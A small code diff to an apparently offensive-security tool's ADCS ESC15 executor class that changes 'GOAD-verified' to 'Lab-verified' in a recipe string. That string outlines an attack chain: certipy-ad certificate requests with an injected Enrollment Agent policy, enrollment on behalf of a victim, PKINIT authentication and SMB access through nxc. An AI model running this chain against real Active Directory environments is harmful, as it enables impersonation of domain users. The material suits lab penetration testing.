@@ -29,7 +29,7 @@ class ADCSESC15Executor(ADCSRequestExecutor):
     template_default = "WebServer"
     template_description = ("V1 server-auth template with enrollee-supplied subject "
                             "and no native Enrollment Agent EKU.")
-    recipe_ref = ("GOAD-verified ADCS-ESC15: certipy-ad req -template <V1> "
+    recipe_ref = ("Lab-verified ADCS-ESC15: certipy-ad req -template <V1> "
                   "-application-policies Enrollment-Agent-OID -> "
                   "req -on-behalf-of <victim> -pfx <agent-pfx> "
                   "-> auth (PKINIT) -> nxc smb --use-kcache; "
